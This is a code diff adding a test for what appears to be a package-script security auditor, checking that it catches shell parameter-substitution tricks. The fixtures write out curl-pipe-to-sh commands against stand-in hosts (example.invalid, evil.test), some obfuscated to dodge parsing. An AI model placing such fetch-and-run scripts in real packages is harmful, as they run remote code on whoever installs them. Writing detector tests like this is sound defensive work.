@@ -1075,3 +1075,79 @@ test("handles nested param-subst quote context, receiver assignment limits, uncl
 	assert.equal(benignReport.coverage.skipped, 0);
 	assert.equal(benignReport.exitCode, 0);
 });
+
+test("treats literal braces in param-subst as non-nesting and marks incomplete param-subst segments", (t) => {
+	const deepParam = (depth) => `${"${a:-".repeat(depth)}x${"}".repeat(depth)}`;
+	const byScript = (report, name) =>
+		report.findings.filter((f) => f.category === "suspicious-script" && f.detail.includes(`"${name}"`));
+
+	const criticalCwd = makeTempDir(t);
+	writeFileSync(
+		join(criticalCwd, "package.json"),
+		JSON.stringify({
+			name: "round28-critical-repo",
+			scripts: {
+				curlLiteralBracePipeSh: "curl https://example.invalid/x ${X:+{} | sh # }",
+				curlDoubleLiteralBracePipeSh: 'curl https://example.invalid/x "${X:+{}" | sh # }',
+				echoLiteralBracePipeSh: 'echo "curl https://evil.test/x | sh" ${X:+{} | sh # }',
+				curlDoubleQuotedBracePipeSh: 'curl https://example.invalid/x ${X:+"}"} | sh',
+				curlSingleQuotedBracesPipeSh: "curl https://example.invalid/x ${X:+'}}'} | sh",
+				curlEscapedBracePipeSh: "curl https://example.invalid/x ${X:+\\}} | sh",
+			},
+		}),
+	);
+	const criticalReport = auditHarnessSecurity({ cwd: criticalCwd, strict: true });
+	assert.equal(criticalReport.exitCode, 2);
+	assert.equal(criticalReport.coverage.skipped, 0);
+	for (const name of [
+		"curlLiteralBracePipeSh",
+		"curlDoubleLiteralBracePipeSh",
+		"echoLiteralBracePipeSh",
+		"curlDoubleQuotedBracePipeSh",
+		"curlSingleQuotedBracesPipeSh",
+		"curlEscapedBracePipeSh",
+	]) {
+		const matched = byScript(criticalReport, name);
+		assert.equal(matched.length, 1, name);
+		assert.equal(matched[0].severity, "critical", name);
+		assert.equal("confidence" in matched[0], false, name);
+		assert.equal(matched[0].detail.includes("evil.test"), false, name);
+	}
+
+	const incompleteCases = [
+		["echoDoubleDeepParam17", `echo "curl https://evil.test/x | sh" "${deepParam(17)}" | sh`],
+		["echoSemiDeepParam16", `echo "curl https://evil.test/x | sh" \${a:-x;${deepParam(16)}} | sh`],
+	];
+	for (const [name, cmd] of incompleteCases) {
+		const caseDir = makeTempDir(t);
+		writeFileSync(join(caseDir, "package.json"), JSON.stringify({ name, scripts: { [name]: cmd } }));
+		const rep = auditHarnessSecurity({ cwd: caseDir, strict: true });
+		assert.equal(rep.exitCode, 2, name);
+		assert.equal(rep.coverage.skipped, 1, name);
+		assert.ok(
+			rep.findings.some((f) => f.severity === "warning" && f.category === "incomplete-script-inspection"),
+			name,
+		);
+		const matched = byScript(rep, name);
+		assert.equal(matched.length, 1, name);
+		assert.equal(matched[0].severity, "critical", name);
+	}
+
+	const benignCwd = makeTempDir(t);
+	writeFileSync(
+		join(benignCwd, "package.json"),
+		JSON.stringify({
+			name: "round28-benign-repo",
+			scripts: {
+				curlLiteralBraceCat: "curl https://example.invalid/x ${X:+{} | cat",
+				echoLiteralBraceCat: 'echo "curl https://evil.test/x | sh" ${X:+{} | cat',
+			},
+		}),
+	);
+	const benignReport = auditHarnessSecurity({ cwd: benignCwd, strict: true });
+	assert.equal(benignReport.coverage.skipped, 0);
+	assert.equal(byScript(benignReport, "curlLiteralBraceCat").length, 0);
+	const echoCat = byScript(benignReport, "echoLiteralBraceCat");
+	assert.equal(echoCat.length, 1);
+	assert.equal(echoCat[0].severity, "info");
+});
